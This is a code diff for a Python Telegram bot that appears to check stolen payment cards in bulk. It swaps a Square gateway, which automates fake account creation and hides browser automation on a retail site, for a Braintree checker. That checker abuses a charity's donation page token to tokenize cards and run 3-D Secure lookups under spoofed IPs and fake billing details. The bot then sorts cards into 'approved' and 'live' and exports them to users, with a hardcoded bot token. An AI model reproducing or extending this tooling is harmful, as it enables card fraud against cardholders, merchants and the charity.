@@ -9,28 +9,42 @@ import asyncio
 import httpx
 import requests
 import json
-import subprocess
-import tempfile
 import threading
+import base64
 from urllib.parse import urlparse
 from fake_useragent import UserAgent
 from datetime import datetime
+from faker import Faker
 
-# ==================== Square Config ====================
-SQUARE_SITE = "https://cosmos-industrial.com"
-SQUARE_PRODUCT_ID = 110  # المنتج الجديد
-SQUARE_PRICE = "5.00"
-SQUARE_UA = (
-    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
-    "(KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
-)
+fake = Faker()
 
-try:
-    from playwright.async_api import async_playwright
-    HAS_PLAYWRIGHT = True
-except ImportError:
-    HAS_PLAYWRIGHT = False
-    print("⚠️ Playwright not installed.")
+# ==================== Braintree Config ====================
+SITE_URL = "https://cllsupport.org.uk"
+DONATE_URL = f"{SITE_URL}/donate/"
+BRAINTREE_GRAPHQL = "https://payments.braintree-api.com/graphql"
+BRAINTREE_API = "https://api.braintreegateway.com"
+
+STATUS_MAP = {
+    "authenticate_successful": "PASSED",
+    "authenticate_attempt_successful": "PASSED",
+    "challenge_required": "OTP_REQUIRED",
+    "authenticate_frictionless_failed": "OTP_REQUIRED",
+    "lookup_card_error": "NOT_ENROLLED",
+    "authenticate_rejected": "DECLINED",
+    "lookup_error": "ERROR",
+    "authenticate_unavailable": "NOT_ENROLLED",
+    "authenticate_error": "ERROR",
+    "no_response": "FAILED",
+}
+
+STATUS_EMOJI = {
+    "PASSED": "✅",
+    "OTP_REQUIRED": "🔐",
+    "NOT_ENROLLED": "⚠️",
+    "DECLINED": "🚫",
+    "FAILED": "❌",
+    "ERROR": "❌",
+}
 
 # ==================== Settings ====================
 TOKEN = '8840828420:AAEzYToODDQIt-gSl89FmaDNhytOH9t4W6M'
@@ -51,25 +65,241 @@ VIP_FILE_LIMIT = 2000
 
 bot = telebot.TeleBot(TOKEN, parse_mode="HTML")
 
-def run_async(coro):
-    result_container = []
-    error_container = []
-    def target():
+# ==================== Braintree Checker ====================
+class BraintreeChecker:
+    def __init__(self):
+        self.session = requests.Session()
+        self.session.headers.update({
+            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/148.0.0.0 Safari/537.36",
+            "Accept": "text/html,application/xhtml+xml",
+            "Accept-Language": "en-GB,en;q=0.9",
+        })
+        self.auth = None
+        self.merch = None
+        self.refresh()
+
+    def refresh(self):
         try:
-            loop = asyncio.new_event_loop()
-            asyncio.set_event_loop(loop)
-            result = loop.run_until_complete(coro)
-            result_container.append(result)
-        except Exception as e:
-            error_container.append(e)
-        finally:
-            loop.close()
-    thread = threading.Thread(target=target)
-    thread.start()
-    thread.join()
-    if error_container:
-        raise error_container[0]
-    return result_container[0] if result_container else None
+            r = self.session.get(DONATE_URL, timeout=20)
+            m = re.search(r'name="clientToken"\s+value="([^"]+)"', r.text)
+            if not m:
+                m = re.search(r'var\s+wc_braintree_client_token\s*=\s*\["(.*?)"\]', r.text)
+            if m:
+                token_b64 = m.group(1)
+                decoded = base64.b64decode(token_b64).decode("utf-8")
+                data = json.loads(decoded)
+                self.auth = data.get("authorizationFingerprint", "")
+                self.merch = data.get("merchantId", "")
+                return bool(self.auth and self.merch)
+        except:
+            pass
+        return False
+
+    def tokenize_card(self, cc, mm, yy, cvv):
+        if len(yy) == 2:
+            yy = "20" + yy
+
+        query = """mutation TokenizeCreditCard($input: TokenizeCreditCardInput!) {
+            tokenizeCreditCard(input: $input) { token creditCard { bin brandCode last4 } }
+        }"""
+
+        variables = {
+            "input": {
+                "creditCard": {
+                    "number": cc,
+                    "expirationMonth": mm,
+                    "expirationYear": yy,
+                    "cvv": cvv,
+                },
+                "options": {"validate": False},
+            }
+        }
+
+        headers = {
+            "User-Agent": fake.user_agent(),
+            "Accept": "application/json",
+            "Authorization": f"Bearer {self.auth}",
+            "Braintree-Version": "2018-05-10",
+            "Content-Type": "application/json",
+        }
+
+        body = {
+            "clientSdkMetadata": {
+                "source": "client",
+                "integration": "custom",
+                "sessionId": str(fake.uuid4()),
+            },
+            "query": query,
+            "variables": variables,
+            "operationName": "TokenizeCreditCard",
+        }
+
+        resp = self.session.post(BRAINTREE_GRAPHQL, headers=headers, json=body, timeout=30)
+        data = resp.json()
+
+        if "errors" in data:
+            err_msg = data["errors"][0].get("message", "Unknown")
+            return None, None, None, err_msg
+
+        token = data["data"]["tokenizeCreditCard"]["token"]
+        card_info = data["data"]["tokenizeCreditCard"]["creditCard"]
+
+        return token, card_info.get("last4", ""), card_info.get("brandCode", "VISA"), None
+
+    def lookup_3ds(self, token, cc):
+        url = f"{BRAINTREE_API}/merchants/{self.merch}/client_api/v1/payment_methods/{token}/three_d_secure/lookup"
+
+        payload = {
+            "amount": "1.00",
+            "browserColorDepth": 24,
+            "browserJavaEnabled": False,
+            "browserJavascriptEnabled": True,
+            "browserLanguage": "en-GB",
+            "browserScreenHeight": 800,
+            "browserScreenWidth": 360,
+            "browserTimeZone": -345,
+            "deviceChannel": "Browser",
+            "additionalInfo": {
+                "ipAddress": fake.ipv4(),
+                "billingLine1": "New York",
+                "billingCity": "New York",
+                "billingState": "NY",
+                "billingPostalCode": "10080",
+                "billingCountryCode": "US",
+                "billingPhoneNumber": "998773772",
+                "billingGivenName": "John",
+                "billingSurname": "Doe",
+                "email": f"john{random.randint(100, 999)}@gmail.com",
+            },
+            "bin": cc[:6],
+            "dfReferenceId": f"0_{fake.uuid4()}",
+            "clientMetadata": {
+                "requestedThreeDSecureVersion": "2",
+                "sdkVersion": "web/3.115.1",
+                "cardinalDeviceDataCollectionTimeElapsed": random.randint(400, 2000),
+                "issuerDeviceDataCollectionTimeElapsed": random.randint(800, 5000),
+                "issuerDeviceDataCollectionResult": True,
+            },
+            "authorizationFingerprint": self.auth,
+            "braintreeLibraryVersion": "braintree/web/3.115.1",
+            "_meta": {
+                "merchantAppId": "cllsupport.org.uk",
+                "platform": "web",
+                "sdkVersion": "3.115.1",
+                "source": "client",
+                "integration": "custom",
+                "integrationType": "custom",
+                "sessionId": str(fake.uuid4()),
+            },
+        }
+
+        resp = self.session.post(
+            url,
+            headers={
+                "User-Agent": fake.user_agent(),
+                "Accept": "application/json",
+                "Content-Type": "application/json",
+            },
+            json=payload,
+            timeout=45,
+        )
+
+        if resp.status_code in [200, 201] and resp.text.strip():
+            return resp.json()
+        return {}
+
+    def parse_status(self, lookup):
+        try:
+            return lookup["paymentMethod"]["threeDSecureInfo"]["status"]
+        except:
+            lookup_str = json.dumps(lookup)
+            for code in STATUS_MAP:
+                if code in lookup_str:
+                    return code
+        return "no_response"
+
+    def get_enrolled(self, lookup, result_code):
+        try:
+            enrolled_raw = lookup["paymentMethod"]["threeDSecureInfo"]["enrolled"]
+            if enrolled_raw == "Y":
+                return "ENROLLED"
+            if enrolled_raw == "N":
+                return "NOT_ENROLLED"
+            if enrolled_raw == "U":
+                return "UNKNOWN"
+        except:
+            pass
+
+        enrolled_map = {
+            "authenticate_successful": "ENROLLED",
+            "authenticate_attempt_successful": "ENROLLED",
+            "challenge_required": "ENROLLED",
+            "authenticate_frictionless_failed": "ENROLLED",
+            "lookup_card_error": "NOT_ENROLLED",
+            "authenticate_rejected": "ENROLLED",
+            "lookup_error": "NOT_ENROLLED",
+            "authenticate_unavailable": "NOT_ENROLLED",
+            "authenticate_error": "NOT_ENROLLED",
+            "no_response": "UNKNOWN",
+        }
+        return enrolled_map.get(result_code, "UNKNOWN")
+
+    def check_card(self, card_input):
+        parts = card_input.strip().replace('/', '|').split('|')
+        if len(parts) < 4:
+            return {
+                'status': 'ERROR',
+                'message': 'INVALID_FORMAT',
+                'brand': 'UNKNOWN',
+                'last4': '0000',
+                'enrolled': 'N/A',
+                'time': 0,
+            }
+
+        cc = parts[0].strip()
+        mm = parts[1].strip().zfill(2)
+        yy = parts[2].strip()
+        cvv = parts[3].strip()
+
+        t0 = time.time()
+
+        token, last4, brand, err = self.tokenize_card(cc, mm, yy, cvv)
+
+        if not token:
+            return {
+                'status': 'FAILED',
+                'message': err or 'TOKEN_FAILED',
+                'brand': self.detect_brand(cc),
+                'last4': cc[-4:],
+                'enrolled': 'N/A',
+                'time': time.time() - t0,
+            }
+
+        lookup = self.lookup_3ds(token, cc)
+        result_code = self.parse_status(lookup)
+        status = STATUS_MAP.get(result_code, "UNKNOWN")
+        enrolled = self.get_enrolled(lookup, result_code)
+
+        return {
+            'status': status,
+            'message': result_code,
+            'brand': brand,
+            'last4': last4,
+            'enrolled': enrolled,
+            'time': time.time() - t0,
+        }
+
+    @staticmethod
+    def detect_brand(cc):
+        if cc.startswith("4"):
+            return "VISA"
+        if cc.startswith("5"):
+            return "MASTERCARD"
+        if cc.startswith("3"):
+            return "AMEX"
+        return "DISCOVER"
+
+bt_checker = BraintreeChecker()
 
 # ==================== Premium Emoji ====================
 PREMIUM_EMOJI_IDS = {
@@ -77,8 +307,8 @@ PREMIUM_EMOJI_IDS = {
     "🔥": "5206607081334906820", "💳": "5445353829304387411", "💵": "5197434882321567830",
     "❌": "6039615816595414817", "⏱": "5382194935057372936", "🏦": "5332455502917949981",
     "🌐": "5447410659077661506", "👤": "6041709716231429926", "🛡": "5197288647275071607",
-    "👑": "6041702032534936873", "🔗": "5933844889652432294", "📊": "5231200819986047254",
-    "🚀": "5195033767969839232", "💎": "6039601162167000043", "✅": "6034891730526935918",
+    "👑": "5256143829672672750", "🔗": "5933844889652432294", "📊": "5231200819986047254",
+    "🚀": "5195033767969839232", "💎": "5352836170709474118", "✅": "6034891730526935918",
     "👥": "6046639187636003094", "🦾": "6042051651462766312", "🌟": "5956369596528204273",
     "💰": "6125337376639161874", "🎉": "6039789659691688114", "🔈": "5388632425314140043",
     "😂": "5352615886131831104", "⭐": "6034999602925542852", "🎺": "5929509352095354418",
@@ -89,7 +319,9 @@ PREMIUM_EMOJI_IDS = {
     "🛍": "5229064374403998351", "🔜": "5440621591387980068", "⏹": "5359543311897998264",
     "ADMIN": "6125216237086579378", "GATE": "5929335569128623821", "BOT": "6039619012051082706",
     "VIP": "6039601162167000043", "TOOLS": "6026056450223116307",
-    "PAYPAL": "5445353829304387411", "STRIPE": "5206607081334906820", "SQUARE": "5231200819986047254"
+    "PAYPAL": "5445353829304387411", "STRIPE": "5206607081334906820",
+    "⛔": "6041670868252237690", "⏺": "6026056450223116307", "😬": "6125216237086579378",
+    "💸️": "6122682287986317242",
 }
 
 def premium_emoji(text):
@@ -102,6 +334,14 @@ def premium_emoji(text):
             doc_id = PREMIUM_EMOJI_IDS[emoji]
             result = result.replace(emoji, f'<tg-emoji emoji-id="{doc_id}">{emoji}</tg-emoji>')
     return result
+
+def get_user_status(user_id):
+    if user_id in ADMINS:
+        return "Admin 👑"
+    elif user_id in VIP_USERS and VIP_USERS[user_id] > time.time():
+        return "Premium 💎"
+    else:
+        return "Free User 🤖"
 
 # ==================== Ban System ====================
 BLOCK_FILE = "blockusers.txt"
@@ -134,279 +374,11 @@ def remove_ban(user_id):
 def banned_guard(message):
     if is_banned(message.from_user.id):
         try:
-            bot.reply_to(message, premium_emoji("You can no longer use the bot to lift the ban. Please contact the admin."))
+            bot.reply_to(message, premium_emoji("⛔ You can no longer use the bot. Please contact the admin."))
         except:
             pass
         return True
     return False
-
-# ==================== Square Logic ====================
-def square_curl(jar, url, *extra):
-    cmd = ["curl", "-sS", "-m", "25", "-c", jar, "-b", jar, "-L"] + [
-        "-A", SQUARE_UA, "--compressed",
-        "-H", "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
-        "-H", "Accept-Language: en-US,en;q=0.9",
-        "-H", "Sec-Fetch-Site: same-origin",
-        "-H", "Sec-Fetch-Mode: navigate",
-        "-H", "Upgrade-Insecure-Requests: 1",
-    ] + list(extra) + [url]
-    return subprocess.run(cmd, capture_output=True, text=True).stdout
-
-def square_parse_jar(jar_path):
-    cookies = []
-    with open(jar_path) as fh:
-        for line in fh:
-            raw = line.rstrip()
-            if not raw:
-                continue
-            if raw.startswith("#HttpOnly_"):
-                raw = raw[len("#HttpOnly_"):]
-            elif raw.startswith("#"):
-                continue
-            parts = raw.split("\t")
-            if len(parts) < 7:
-                continue
-            cookies.append({
-                "name": parts[5],
-                "value": parts[6],
-                "domain": ".cosmos-industrial.com",
-                "path": parts[2],
-                "secure": parts[3].upper() == "TRUE",
-                "httpOnly": True,
-                "sameSite": "Lax",
-            })
-    return cookies
-
-def square_curl_flow(zip_code):
-    jar = tempfile.mktemp()
-    ts = int(time.time() * 1000)
-    email = f"c{ts}@example.com"
-    password = "TestPass123!"
-
-    square_curl(jar, SQUARE_SITE + "/")
-    lines = open(jar).read().splitlines()
-    if not any("cookie_test" in line for line in lines):
-        lines.append(".cosmos-industrial.com\tTRUE\t/\tTRUE\t0\tcookie_test\tplease_accept_for_session")
-        open(jar, "w").write("\n".join(lines) + "\n")
-
-    page = square_curl(jar, SQUARE_SITE + "/index.php?main_page=create_account")
-    m = re.search(r'name="securityToken" value="([^"]+)"', page)
-    if not m:
-        return jar, {"error": "reg_token_missing"}
-
-    square_curl(
-        jar,
-        SQUARE_SITE + "/index.php?main_page=create_account&action=process",
-        "-H", f"Referer: {SQUARE_SITE}/index.php?main_page=create_account",
-        "--data-urlencode", f"securityToken={m.group(1)}",
-        "--data-urlencode", "action=process",
-        "--data-urlencode", "email_pref_html=email_format",
-        "--data-urlencode", "firstname=Test",
-        "--data-urlencode", "lastname=User",
-        "--data-urlencode", "street_address=123 Main St",
-        "--data-urlencode", "suburb=",
-        "--data-urlencode", "city=Austin",
-        "--data-urlencode", "zone_country_id=223",
-        "--data-urlencode", "country=223",
-        "--data-urlencode", "zone_id=57",
-        "--data-urlencode", "state=Texas",
-        "--data-urlencode", f"postcode={zip_code}",
-        "--data-urlencode", "telephone=5125551234",
-        "--data-urlencode", f"email_address={email}",
-        "--data-urlencode", f"password={password}",
-        "--data-urlencode", f"confirmation={password}",
-        "--data-urlencode", "newsletter=",
-        "--data-urlencode", "email_format=HTML",
-    )
-
-    square_curl(jar, SQUARE_SITE + f"/index.php?main_page=product_info&products_id={SQUARE_PRODUCT_ID}&action=buy_now")
-
-    page = square_curl(jar, SQUARE_SITE + "/index.php?main_page=checkout_shipping")
-    m = re.search(r'name="securityToken" value="([^"]+)"', page)
-    if not m:
-        return jar, {"error": "ship_token_missing"}
-
-    square_curl(
-        jar,
-        SQUARE_SITE + "/index.php?main_page=checkout_shipping&action=process",
-        "-H", f"Referer: {SQUARE_SITE}/index.php?main_page=checkout_shipping",
-        "--data-urlencode", f"securityToken={m.group(1)}",
-        "--data-urlencode", "action=process",
-        "--data-urlencode", "shipping=zones_zones",
-    )
-
-    page = square_curl(jar, SQUARE_SITE + "/index.php?main_page=checkout_payment")
-    if "Step 2 of 3" not in page:
-        return jar, {"error": "payment_page_not_reached"}
-
-    return jar, {"ok": True}
-
-async def square_pw_submit(browser, jar_path, cc, exp, cvv):
-    cookies = square_parse_jar(jar_path)
-    ctx = await browser.new_context(
-        user_agent=SQUARE_UA,
-        viewport={"width": 1366, "height": 900},
-        locale="en-US",
-    )
-    await ctx.add_init_script("Object.defineProperty(navigator,'webdriver',{get:()=>undefined});")
-    await ctx.add_cookies(cookies)
-    page = await ctx.new_page()
-
-    try:
-        await page.goto(
-            SQUARE_SITE + "/index.php?main_page=checkout_payment",
-            wait_until="networkidle",
-            timeout=60000,
-        )
-        if "Step 2" not in await page.title():
-            return {"error": "session_lost"}
-
-        await page.check('input[name="payment"][value="square_webPay"]')
-        await page.wait_for_timeout(6000)
-
-        frame = next((f for f in page.frames if "single-card-element" in f.url), None)
-        if not frame:
-            return {"error": "square_iframe_missing"}
-
-        await frame.fill("#cardNumber", cc)
-        await page.wait_for_timeout(250)
-        await frame.fill("#expirationDate", exp)
-        await page.wait_for_timeout(250)
-        await frame.fill("#cvv", cvv)
-        await page.wait_for_timeout(800)
-
-        async with page.expect_navigation(timeout=120000):
-            await page.click('input[type="submit"][value*="Continue"]')
-
-        if "Step 3" not in await page.title():
-            return {"error": "step3_not_reached"}
-
-        hidden = await page.eval_on_selector_all(
-            "input[type=hidden]",
-            "els => els.map(e => ({name: e.name, val: e.value}))",
-        )
-        nonce = None
-        for h in hidden:
-            if h["name"] == "square_webPay_tokenResult":
-                try:
-                    nonce = json.loads(h["val"]).get("token")
-                except Exception:
-                    pass
-
-        try:
-            async with page.expect_navigation(timeout=120000):
-                await page.click('input[type="submit"][value*="Confirm"]')
-        except Exception:
-            pass
-
-        body = await page.text_content("body")
-        result = "UNKNOWN"
-        m = re.search(r"\[([A-Z_]{3,50})\]", body)
-        if m:
-            result = m.group(1)
-        for kw in ("APPROVED", "thank you for your order", "Order Confirmed"):
-            if kw.lower() in body.lower():
-                result = "APPROVED"
-                break
-
-        return {"result": result, "nonce": nonce}
-
-    except Exception as exc:
-        return {"error": f"{type(exc).__name__}: {exc}"}
-    finally:
-        await ctx.close()
-
-async def square_run_check_async(cc, mm, yy, cvv, zip_code):
-    jar, state = square_curl_flow(zip_code)
-
-    if not state.get("ok"):
-        if os.path.exists(jar):
-            os.unlink(jar)
-        return {
-            "approved": False,
-            "message": state.get("error", "flow_failed"),
-            "status": "Declined",
-        }
-
-    exp = f"{int(mm):02d}{yy[-2:]}"
-
-    try:
-        async with async_playwright() as pw:
-            browser = await pw.chromium.launch(
-                headless=True,
-                args=["--no-sandbox", "--disable-blink-features=AutomationControlled"],
-            )
-            try:
-                raw = await square_pw_submit(browser, jar, cc, exp, cvv)
-            finally:
-                await browser.close()
-    finally:
-        if os.path.exists(jar):
-            os.unlink(jar)
-
-    return raw
-
-def square_classify(raw):
-    if "error" in raw:
-        return False, raw["error"], "Declined"
-
-    code = raw.get("result", "UNKNOWN")
-
-    if code == "APPROVED":
-        return True, "CHARGED", "Approved"
-
-    if code == "GENERIC_DECLINE" or "DECLINE" in code:
-        return False, f"DECLINED - {code}", "Declined"
-
-    if any(tag in code for tag in ("CVV", "AVS", "INSUFFICIENT", "INCORRECT")):
-        return True, code, "Approved"
-
-    return False, code, "Declined"
-
-def check_square_sync(card_str):
-    try:
-        parts = card_str.strip().split("|")
-        if len(parts) < 4:
-            return {'card': card_str, 'status': 'ERROR', 'message': 'Invalid format',
-                    'time': 0, 'bin': '', 'bin_info': '', 'approved': False}
-        cc, mm, yy, cvv = parts[0], parts[1], parts[2], parts[3]
-        started = time.time()
-        
-        result_container = []
-        error_container = []
-        def run_square():
-            try:
-                loop = asyncio.new_event_loop()
-                asyncio.set_event_loop(loop)
-                raw = loop.run_until_complete(square_run_check_async(cc, mm, yy, cvv, "78701"))
-                result_container.append(raw)
-            except Exception as e:
-                error_container.append(e)
-            finally:
-                loop.close()
-        
-        t = threading.Thread(target=run_square)
-        t.start()
-        t.join()
-        
-        if error_container:
-            raise error_container[0]
-        
-        raw = result_container[0]
-        elapsed = round(time.time() - started, 2)
-        approved, message, status = square_classify(raw)
-        return {
-            'card': card_str,
-            'status': 'CHARGE' if approved and message == 'CHARGED' else ('APPROVED' if approved else 'DECLINED'),
-            'message': message,
-            'time': elapsed,
-            'bin': cc[:6],
-            'bin_info': '',
-            'approved': approved,
-        }
-    except Exception as e:
-        return {'card': card_str, 'status': 'ERROR', 'message': str(e)[:120],
-                'time': 0, 'bin': '', 'bin_info': '', 'approved': False}
 
 # ==================== BIN Info ====================
 async def get_bin_info(bin_number):
@@ -487,7 +459,6 @@ class PayPalCommerce:
         self.donation = "1.00"
         self.currency = "USD"
         self.minimum_amount = "1.00"
-        self.available_amounts = []
         self.r = requests.Session()
         self.r.verify = False
         self.uu = UserAgent()
@@ -1051,7 +1022,7 @@ def check_stripe_sync(card, key_id="1"):
         except:
             pass
 
-# ==================== Hit Sender ====================
+# ==================== Hit Sender (PayPal & Stripe Only) ====================
 async def send_hit(chat_id, hit_counter, username, status_text, response, gateway_name):
     hit_text = f"""⚡ 𝗵𝗶𝘁 𝗗𝗲𝘁𝗲𝗰𝘁𝗲𝗱 #{hit_counter} 📌
 - - - - - - - - - - - - - - - - - - - - - -
@@ -1066,15 +1037,111 @@ async def send_hit(chat_id, hit_counter, username, status_text, response, gatewa
     except:
         pass
 
-# ==================== File Processing ====================
-async def process_square_file(file_path, chat_id, gateway_name="Square 5$", username="Unknown"):
-    global hit_counter
+# ==================== Formatters ====================
+async def format_response(card_full, status, response, taken, gateway_url, gateway_num, username, user_status, mode="Single"):
+    bin_number = card_full.split("|")[0][:6]
+    info, bank, country = await get_bin_info(bin_number)
+    if status == "approved":
+        status_emoji = "🔥"
+        status_text = "Charge"
+    elif status == "live":
+        status_emoji = "💵"
+        status_text = "Insufficient Funds"
+    else:
+        status_emoji = "❌"
+        status_text = "Declined"
+    gateway_info = ""
+    if gateway_url and gateway_num:
+        gateway_info = f"\n🔗 𝐆𝐚𝐭𝐞 #{gateway_num}: <code>{gateway_url}</code>"
+    return premium_emoji(f"""💳 #PayPal [{mode}]
+- - - - - - - - - - - - - - - - - - - - - -
+💳 𝗖𝗖 : <code>{card_full}</code>
+📌 𝗥𝗲𝘀𝗽𝗼𝗻𝘀𝗲 : <code>{response}</code>
+{status_emoji} 𝗦𝘁𝗮𝘁𝘂𝘀 : {status_text}
+⏱ 𝗧𝗶𝗺𝗲 : <code>{taken}s</code>
+- - - - - - - - - - - - - - - - - - - - - -
+📊 𝗜𝗻𝗳𝗼 : <code>{info}</code>
+🏦 𝗕𝗮𝗻𝗸 : <code>{bank}</code>
+🌐 𝗖𝗼𝘂𝗻𝘁𝗿𝘆 : <code>{country}</code>
+👤 𝗥𝗲𝗾 𝗕𝘆 : @{username} ({user_status}){gateway_info}
+- - - - - - - - - - - - - - - - - - - - - -
+🤖 checker v1""")
+
+async def format_stripe_response(card_full, result, taken, username, user_status, mode="Single"):
+    bin_number = card_full.split("|")[0][:6]
+    info, bank, country = await get_bin_info(bin_number)
+    result_upper = str(result).upper()
+    if "CHARGE" in result_upper or "SUCCEEDED" in result_upper:
+        status_emoji = "🔥"
+        status_text = "Charge $1"
+    elif "INSUFFICIENT" in result_upper:
+        status_emoji = "💵"
+        status_text = "Insufficient Funds"
+    elif "LIVE" in result_upper:
+        status_emoji = "💵"
+        status_text = "Live"
+    else:
+        status_emoji = "❌"
+        status_text = "Declined"
+    return premium_emoji(f"""💳 #Stripe [{mode}]
+- - - - - - - - - - - - - - - - - - - - - -
+💳 𝗖𝗖 : <code>{card_full}</code>
+📌 𝗥𝗲𝘀𝗽𝗼𝗻𝘀𝗲 : <code>{result}</code>
+{status_emoji} 𝗦𝘁𝗮𝘁𝘂𝘀 : {status_text}
+⏱ 𝗧𝗶𝗺𝗲 : <code>{taken}s</code>
+- - - - - - - - - - - - - - - - - - - - - -
+📊 𝗜𝗻𝗳𝗼 : <code>{info}</code>
+🏦 𝗕𝗮𝗻𝗸 : <code>{bank}</code>
+🌐 𝗖𝗼𝘂𝗻𝘁𝗿𝘆 : <code>{country}</code>
+👤 𝗥𝗲𝗾 𝗕𝘆 : @{username} ({user_status})
+- - - - - - - - - - - - - - - - - - - - - -
+🤖 checker v1""")
+
+async def format_braintree_response(card_full, result_dict, taken, username, user_status, mode="Single"):
+    bin_number = card_full.split("|")[0][:6]
+    info, bank, country = await get_bin_info(bin_number)
+    status = result_dict.get('status', 'ERROR')
+    message = result_dict.get('message', '')
+    if status in ('PASSED', 'OTP_REQUIRED'):
+        display_status = 'approved'
+        status_emoji = '⚠️'
+    elif status == 'DECLINED':
+        display_status = 'declined'
+        status_emoji = '🚫'
+    elif status == 'NOT_ENROLLED':
+        display_status = 'not enrolled'
+        status_emoji = '⚠️'
+    else:
+        display_status = 'error'
+        status_emoji = '❌'
+    return premium_emoji(f"""💳 #brantree_3ds [{mode}]
+- - - - - - - - - - - - - - - - - - - - - -
+💳 𝗖𝗖 : <code>{card_full}</code>
+📌 𝗥𝗲𝘀𝗽𝗼𝗻𝘀𝗲 : <code>{message}</code>
+{status_emoji} 𝗦𝘁𝗮𝘁𝘂𝘀 : {display_status}
+⏱ 𝗧𝗶𝗺𝗲 : <code>{taken}s</code>
+- - - - - - - - - - - - - - - - - - - - - -
+📊 𝗜𝗻𝗳𝗼 : <code>{info}</code>
+🏦 𝗕𝗮𝗻𝗸 : <code>{bank}</code>
+🌐 𝗖𝗼𝘂𝗻𝘁𝗿𝘆 : <code>{country}</code>
+👤 𝗥𝗲𝗾 𝗕𝘆 : @{username} ({user_status})
+- - - - - - - - - - - - - - - - - - - - - -
+🤖 checker v1""")
+
+# ==================== File Processing (Braintree) ====================
+async def process_braintree_file(file_path, chat_id, gateway_name="Braintree 3DS", username="Unknown"):
     user_id = chat_id
     stop_users[user_id] = False
     try:
-        approved = live = declined = 0
+        passed_count = 0
+        otp_count = 0
+        declined_count = 0
+        not_enrolled_count = 0
+        failed_count = 0
+        error_count = 0
         card_counter = 0
-        panel_msg = bot.send_message(chat_id, premium_emoji("💳 Square 5$ Checking..."))
+        approved_cards = []
+        panel_msg = bot.send_message(chat_id, premium_emoji("💳 Braintree 3DS Checking..."))
         loop = asyncio.get_event_loop()
         with open(file_path, 'r', encoding='utf-8', errors='ignore') as f:
             all_cards = f.readlines()
@@ -1087,45 +1154,46 @@ async def process_square_file(file_path, chat_id, gateway_name="Square 5$", user
         if total_cards == 0:
             bot.send_message(chat_id, premium_emoji("❌ No valid cards found."))
             return
+        user_status = get_user_status(user_id)
         for card_full in valid_cards:
             if stop_users.get(user_id):
                 bot.send_message(chat_id, premium_emoji("🛑 Stopped."))
-                return
+                break
             card_counter += 1
             start_time = time.time()
-            result_dict = await loop.run_in_executor(None, check_square_sync, card_full)
+            result_dict = await loop.run_in_executor(None, bt_checker.check_card, card_full)
             taken = round(time.time() - start_time, 2)
             status = result_dict.get('status', 'ERROR')
             message = result_dict.get('message', '')
-            if status == 'CHARGE':
-                approved += 1
-                text = await format_square_response(card_full, result_dict, taken, user_id, "Mass")
-                msg = bot.send_message(chat_id, text)
-                try:
-                    bot.pin_chat_message(chat_id, msg.message_id, disable_notification=True)
-                except:
-                    pass
-                hit_counter += 1
-                await send_hit(chat_id, hit_counter, username, "🔥 Charge 5$", message, gateway_name)
-            elif status == 'APPROVED':
-                live += 1
-                text = await format_square_response(card_full, result_dict, taken, user_id, "Mass")
+            enrolled = result_dict.get('enrolled', 'N/A')
+            if status == 'PASSED':
+                passed_count += 1
+                approved_cards.append(f"{card_full} | PASSED | {message} | Enrolled: {enrolled}")
+                text = await format_braintree_response(card_full, result_dict, taken, username, user_status, "Mass")
                 bot.send_message(chat_id, text)
-                hit_counter += 1
-                await send_hit(chat_id, hit_counter, username, "💵 " + message, message, gateway_name)
+            elif status == 'OTP_REQUIRED':
+                otp_count += 1
+                approved_cards.append(f"{card_full} | OTP_REQUIRED | {message} | Enrolled: {enrolled}")
+                text = await format_braintree_response(card_full, result_dict, taken, username, user_status, "Mass")
+                bot.send_message(chat_id, text)
+            elif status == 'DECLINED':
+                declined_count += 1
+            elif status == 'NOT_ENROLLED':
+                not_enrolled_count += 1
+            elif status == 'FAILED':
+                failed_count += 1
             else:
-                declined += 1
-            
+                error_count += 1
             markup = types.InlineKeyboardMarkup()
             markup.add(types.InlineKeyboardButton("🛑 STOP", callback_data=f"stop_mass_{user_id}"))
-            
+            emoji = STATUS_EMOJI.get(status, '❓')
             panel = f"""⚡ {gateway_name}
 ⏱ 𝐓𝐢𝐦𝐞: <code>{taken}s</code>
-⚡ 𝐑𝐞𝐬𝐮𝐥𝐭: <code>{status}: {message[:60]}</code>
+{emoji} 𝐑𝐞𝐬𝐮𝐥𝐭: <code>{status}: {message[:60]}</code>
 - - - - - - - - - - - - - - - -
-🔥 𝐂𝐡𝐚𝐫𝐠𝐞: <code>{approved}</code>
-💵 𝐋𝐢𝐯𝐞: <code>{live}</code>
-❌ 𝐃𝐞𝐜𝐥𝐢𝐧𝐞𝐝: <code>{declined}</code>
+✅ 𝐀𝐩𝐩𝐫𝐨𝐯𝐞𝐝: <code>{passed_count + otp_count}</code>
+🚫 𝐃𝐞𝐜𝐥𝐢𝐧𝐞𝐝: <code>{declined_count}</code>
+⚠️ 𝐍𝐨𝐭 𝐄𝐧𝐫𝐨𝐥𝐥𝐞𝐝: <code>{not_enrolled_count}</code>
 - - - - - - - - - - - - - - - -
 💳 𝐂𝐚𝐫𝐝: <code>{card_full}</code>
 - - - - - - - - - - - - - - - -
@@ -1135,10 +1203,22 @@ async def process_square_file(file_path, chat_id, gateway_name="Square 5$", user
             except:
                 pass
             await asyncio.sleep(1)
-        bot.send_message(chat_id, premium_emoji(f"🚀 {gateway_name} complete!\n📊 Total: {card_counter} | 🔥 {approved} | 💵 {live} | ❌ {declined}"))
+        bot.send_message(chat_id, premium_emoji(f"🚀 {gateway_name} complete!\n📊 Total: {card_counter}\n✅ Approved: {passed_count + otp_count} (PASSED: {passed_count} | OTP: {otp_count})\n🚫 Declined: {declined_count}\n⚠️ Not Enrolled: {not_enrolled_count}"))
+        if approved_cards:
+            approved_file = f"approved_{user_id}_{int(time.time())}.txt"
+            with open(approved_file, 'w', encoding='utf-8') as f:
+                f.write("\n".join(approved_cards))
+            with open(approved_file, 'rb') as f:
+                bot.send_document(chat_id, f, caption=premium_emoji(f"✅ 𝐀𝐏𝐏𝐑𝐎𝐕𝐄𝐃 𝐂𝐚𝐫𝐝𝐬\n📊 Total: <code>{len(approved_cards)}</code>\n🔐 OTP: {otp_count} | ✅ PASSED: {passed_count}"))
+            os.remove(approved_file)
+        try:
+            os.remove(file_path)
+        except:
+            pass
     except Exception as e:
         bot.send_message(chat_id, premium_emoji(f"❌ Error: {e}"))
 
+# ==================== File Processing (PayPal) ====================
